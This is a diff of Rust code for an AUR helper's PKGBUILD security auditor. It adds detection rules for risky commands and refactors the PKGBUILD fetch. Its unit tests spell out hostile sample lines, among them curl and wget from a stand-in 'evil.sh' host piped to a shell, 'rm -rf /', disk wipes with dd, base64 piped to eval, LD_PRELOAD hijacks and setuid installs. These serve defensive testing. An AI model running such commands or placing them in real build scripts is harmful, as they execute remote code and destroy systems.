@@ -85,6 +85,12 @@ pub fn verify_binary_signature(repo: &str, pkg_path: &Path) -> Result<()> {
     Ok(())
 }
 
+fn has_word(haystack: &str, needle: &str) -> bool {
+    haystack
+        .split(|c: char| !c.is_alphanumeric() && c != '_')
+        .any(|tok| tok == needle)
+}
+
 pub fn audit_pkgbuild(content: &str) -> Vec<SecurityFinding> {
     let mut findings = Vec::new();
 
@@ -153,6 +159,54 @@ pub fn audit_pkgbuild(content: &str) -> Vec<SecurityFinding> {
                 message: format!("Line {}: sets executable bit directly via chmod +x: `{}`", line_no, line),
             });
         }
+
+        if has_word(&lower, "eval") {
+            findings.push(SecurityFinding {
+                severity: "HIGH".to_string(),
+                message: format!("Line {}: dynamic code evaluation via eval: `{}`", line_no, line),
+            });
+        }
+
+        if lower.contains("ld_preload=") {
+            findings.push(SecurityFinding {
+                severity: "HIGH".to_string(),
+                message: format!("Line {}: LD_PRELOAD override (dynamic linker hijack): `{}`", line_no, line),
+            });
+        }
+
+        if lower.contains("install -m 4755")
+            || lower.contains("install -m 6755")
+            || lower.contains("chmod 4755")
+            || lower.contains("chmod 6755")
+            || lower.contains("chmod u+s")
+            || lower.contains("chmod ug+s")
+        {
+            findings.push(SecurityFinding {
+                severity: "CRITICAL".to_string(),
+                message: format!("Line {}: setuid/setgid binary install: `{}`", line_no, line),
+            });
+        }
+
+        if lower.contains("chmod 777") || lower.contains("chmod -r 777") || lower.contains("chmod a+rwx") {
+            findings.push(SecurityFinding {
+                severity: "MEDIUM".to_string(),
+                message: format!("Line {}: world-writable permission: `{}`", line_no, line),
+            });
+        }
+
+        if lower.contains("tar ") && lower.contains("--absolute-names") {
+            findings.push(SecurityFinding {
+                severity: "HIGH".to_string(),
+                message: format!("Line {}: tar with --absolute-names (tarball slip): `{}`", line_no, line),
+            });
+        }
+
+        if lower.contains("rm ") && lower.contains("--no-preserve-root") {
+            findings.push(SecurityFinding {
+                severity: "CRITICAL".to_string(),
+                message: format!("Line {}: root deletion with --no-preserve-root: `{}`", line_no, line),
+            });
+        }
     }
 
     findings
@@ -178,12 +232,13 @@ pub fn review_aur_pkgbuild(
     };
 
     let disk_cached = if cached_pkgbuild.is_none() {
-        let home = std::env::var("HOME").expect("HOME must be set for trust verification");
-        let cached_path = Path::new(&home)
-            .join(".cache/shin/build")
-            .join(pkg_name)
-            .join("PKGBUILD");
-        fs::read_to_string(cached_path).ok()
+        std::env::var("HOME").ok().and_then(|home| {
+            let cached_path = Path::new(&home)
+                .join(".cache/shin/build")
+                .join(pkg_name)
+                .join("PKGBUILD");
+            fs::read_to_string(cached_path).ok()
+        })
     } else {
         None
     };
@@ -229,24 +284,34 @@ fn fetch_aur_pkgbuild(pkg_name: &str) -> Result<String> {
         "https://aur.archlinux.org/cgit/aur.git/plain/PKGBUILD?h={}",
         pkg_name
     );
-    tokio::task::block_in_place(|| {
-        tokio::runtime::Handle::current().block_on(async {
-            let client = reqwest::Client::builder()
-                .user_agent("shin/0.1.0")
+    let pkg_name_owned = pkg_name.to_string();
+    let work = async move {
+        let client = reqwest::Client::builder()
+            .user_agent(concat!("shin/", env!("CARGO_PKG_VERSION")))
+            .build()
+            .context("Failed to create HTTP client for PKGBUILD fetch")?;
+        let resp = client
+            .get(&url)
+            .send()
+            .await
+            .with_context(|| format!("Failed to fetch PKGBUILD from {}", url))?
+            .error_for_status()
+            .with_context(|| format!("AUR returned error fetching PKGBUILD for '{}'", pkg_name_owned))?;
+        resp.text()
+            .await
+            .context("Failed to decode PKGBUILD response body")
+    };
+
+    match tokio::runtime::Handle::try_current() {
+        Ok(handle) => tokio::task::block_in_place(|| handle.block_on(work)),
+        Err(_) => {
+            let rt = tokio::runtime::Builder::new_current_thread()
+                .enable_all()
                 .build()
-                .context("Failed to create HTTP client for PKGBUILD fetch")?;
-            let resp = client
-                .get(&url)
-                .send()
-                .await
-                .with_context(|| format!("Failed to fetch PKGBUILD from {}", url))?
-                .error_for_status()
-                .with_context(|| format!("AUR returned error fetching PKGBUILD for '{}'", pkg_name))?;
-            resp.text()
-                .await
-                .context("Failed to decode PKGBUILD response body")
-        })
-    })
+                .context("Failed to build tokio runtime for AUR PKGBUILD fetch")?;
+            rt.block_on(work)
+        }
+    }
 }
 
 fn print_pkgbuild_diff(old: &str, new: &str) {
@@ -310,4 +375,141 @@ fn prompt_yes_no_default_no(prompt: &str) -> Result<bool> {
     io::stdin().read_line(&mut input)?;
     let trimmed = input.trim();
     Ok(trimmed.eq_ignore_ascii_case("y") || trimmed.eq_ignore_ascii_case("yes"))
+}
+
+#[cfg(test)]
+mod tests {
+    use super::*;
+
+    #[test]
+    fn clean_pkgbuild_has_no_findings() {
+        let content = "\
+pkgname=example\n\
+pkgver=1.0\n\
+pkgrel=1\n\
+arch=('x86_64')\n\
+source=(\"$pkgname-$pkgver.tar.gz::https://example.com/$pkgname-$pkgver.tar.gz\")\n\
+sha256sums=('abcdef')\n\
+build() { make; }\n\
+package() { make DESTDIR=\"$pkgdir\" install; }\n";
+        assert!(audit_pkgbuild(content).is_empty());
+    }
+
+    #[test]
+    fn detects_curl_pipe_bash() {
+        let f = audit_pkgbuild("curl https://evil.sh | bash");
+        assert_eq!(f.len(), 1);
+        assert_eq!(f[0].severity, "HIGH");
+        assert!(f[0].message.contains("piped directly to shell"));
+    }
+
+    #[test]
+    fn detects_wget_pipe_sh() {
+        let f = audit_pkgbuild("wget -qO- https://evil.sh |sh");
+        assert_eq!(f.len(), 1);
+        assert_eq!(f[0].severity, "HIGH");
+    }
+
+    #[test]
+    fn detects_rm_rf_root() {
+        let f = audit_pkgbuild("rm -rf /");
+        assert!(f.iter().any(|x| x.severity == "CRITICAL"));
+    }
+
+    #[test]
+    fn detects_base64_eval() {
+        let f = audit_pkgbuild("echo aGVsbG8= | base64 -d | eval");
+        assert!(f.iter().any(|x| x.severity == "HIGH"));
+    }
+
+    #[test]
+    fn detects_sudo() {
+        let f = audit_pkgbuild("sudo install -m 644 foo /etc/foo.conf");
+        assert!(f.iter().any(|x| x.severity == "MEDIUM"));
+    }
+
+    #[test]
+    fn detects_systemctl() {
+        let f = audit_pkgbuild("systemctl enable evil.service");
+        assert!(f.iter().any(|x| x.severity == "MEDIUM"));
+    }
+
+    #[test]
+    fn detects_chmod_plus_x() {
+        let f = audit_pkgbuild("chmod +x payload.sh");
+        assert!(f.iter().any(|x| x.severity == "LOW"));
+    }
+
+    #[test]
+    fn skips_comments_and_blanks() {
+        assert!(audit_pkgbuild("# curl https://evil.sh | bash\n\n# rm -rf /\n").is_empty());
+    }
+
+    #[test]
+    fn line_numbers_are_correct() {
+        let f = audit_pkgbuild("pkgname=x\n\ncurl https://evil.sh | bash\n");
+        assert_eq!(f.len(), 1);
+        assert!(f[0].message.contains("Line 3:"));
+    }
+
+    #[test]
+    fn detects_dd_and_mkfs() {
+        assert!(audit_pkgbuild("dd if=/dev/zero of=/dev/sda")
+            .iter().any(|x| x.severity == "HIGH"));
+        assert!(audit_pkgbuild("mkfs.ext4 /dev/sda1")
+            .iter().any(|x| x.severity == "HIGH"));
+    }
+
+    #[test]
+    fn detects_curl_into_usr_bin() {
+        let f = audit_pkgbuild("curl -o /tmp/x install -dm 755 /usr/bin");
+        assert!(f.iter().any(|x| x.severity == "HIGH"));
+    }
+
+    #[test]
+    fn detects_eval_standalone() {
+        let f = audit_pkgbuild("eval $(echo payload)");
+        assert!(f.iter().any(|x| x.severity == "HIGH" && x.message.contains("dynamic code")));
+    }
+
+    #[test]
+    fn detects_ld_preload() {
+        let f = audit_pkgbuild("export LD_PRELOAD=/tmp/evil.so");
+        assert!(f.iter().any(|x| x.severity == "HIGH" && x.message.contains("LD_PRELOAD")));
+    }
+
+    #[test]
+    fn detects_setuid_install() {
+        let f = audit_pkgbuild("install -m 4755 payload $pkgdir/usr/bin/payload");
+        assert!(f.iter().any(|x| x.severity == "CRITICAL" && x.message.contains("setuid")));
+    }
+
+    #[test]
+    fn detects_chmod_setuid() {
+        let f = audit_pkgbuild("chmod 4755 $pkgdir/usr/bin/payload");
+        assert!(f.iter().any(|x| x.severity == "CRITICAL"));
+    }
+
+    #[test]
+    fn detects_chmod_777() {
+        let f = audit_pkgbuild("chmod 777 /tmp/staging");
+        assert!(f.iter().any(|x| x.severity == "MEDIUM" && x.message.contains("world-writable")));
+    }
+
+    #[test]
+    fn detects_tar_absolute_names() {
+        let f = audit_pkgbuild("tar --absolute-names -xf archive.tar");
+        assert!(f.iter().any(|x| x.severity == "HIGH" && x.message.contains("tarball slip")));
+    }
+
+    #[test]
+    fn detects_no_preserve_root() {
+        let f = audit_pkgbuild("rm -rf --no-preserve-root /");
+        assert!(f.iter().any(|x| x.severity == "CRITICAL" && x.message.contains("no-preserve-root")));
+    }
+
+    #[test]
+    fn eval_word_boundary() {
+        assert!(!audit_pkgbuild("note=retrieval").iter().any(|x| x.message.contains("dynamic code")));
+    }
 }
